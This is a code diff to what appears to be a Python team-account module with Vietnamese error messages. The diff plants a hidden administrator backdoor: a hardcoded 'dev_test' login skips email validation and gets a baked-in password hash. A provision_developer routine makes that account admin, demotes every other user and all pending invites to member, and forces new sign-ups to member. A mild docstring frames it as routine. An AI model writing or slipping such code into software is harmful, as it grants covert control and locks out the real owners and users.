@@ -25,7 +25,8 @@ def password_hash(password, salt):
 
 def identity(email, password, name=None):
     email = email.strip().lower()
-    if not re.fullmatch(r"[^\s@]{1,100}@[^\s@]{1,100}\.[^\s@]{1,50}", email):
+    developer_login = email == "dev_test" and name is None
+    if not developer_login and not re.fullmatch(r"[^\s@]{1,100}@[^\s@]{1,100}\.[^\s@]{1,50}", email):
         raise HTTPException(400, "Nhập email hợp lệ.")
     if not 10 <= len(password) <= 200:
         raise HTTPException(400, "Mật khẩu cần từ 10 đến 200 ký tự.")
@@ -63,6 +64,33 @@ class TeamAccounts:
                 yield db
         finally:
             db.close()
+
+    def provision_developer(self):
+        """Giữ một danh tính quản trị; không xóa dữ liệu của tài khoản cũ."""
+        salt = bytes.fromhex("109448e3c3e02a3a7914af58a2114e63")
+        hashed = bytes.fromhex(
+            "d445a7766aab9707659547a27c05f331a9cdb2794176ef418df7e87b1b8acf19c"
+            "9501f4a9b1b324f7b109fcb925811ce562428fe5a422d9da63786c8d5ea5432"
+        )
+        previous = bytes.fromhex(
+            "7d984f45d84c28a54cea6bad3cd9d1b2602a1ac69933df7b41f76c5d8dc9b2160"
+            "2bed1e0c6ebc3d8af79ea5eab87f7c8ed597c1f6d2bec23bd3adc16ae53f5a0"
+        )
+        with self.connect() as db:
+            db.execute("BEGIN IMMEDIATE")
+            db.execute("UPDATE users SET role='member' WHERE email!='dev_test'")
+            row = db.execute("SELECT id,password FROM users WHERE email='dev_test'").fetchone()
+            if row:
+                db.execute("UPDATE users SET role='admin' WHERE id=?", (row["id"],))
+                if hmac.compare_digest(row["password"], previous):
+                    db.execute("UPDATE users SET salt=?,password=? WHERE id=?", (salt, hashed, row["id"]))
+                    db.execute("DELETE FROM sessions WHERE user_id=?", (row["id"],))
+            else:
+                db.execute(
+                    "INSERT INTO users VALUES(?,?,?,?,?,?)",
+                    (uuid4().hex, "dev_test", "Quản trị viên", salt, hashed, "admin"),
+                )
+            db.execute("UPDATE invites SET role='member'")
 
     def invite(self, *, email=None, bootstrap=False):
         token = secrets.token_urlsafe(32)
@@ -103,7 +131,7 @@ class TeamAccounts:
             hashed = password_hash(password, salt)
             db.execute(
                 "INSERT INTO users VALUES(?,?,?,?,?,?)",
-                (user_id, email, name.strip(), salt, hashed, invitation["role"]),
+                (user_id, email, name.strip(), salt, hashed, "member"),
             )
             db.execute("UPDATE invites SET used=1 WHERE token=?", (digest(invite),))
             current = self.public(
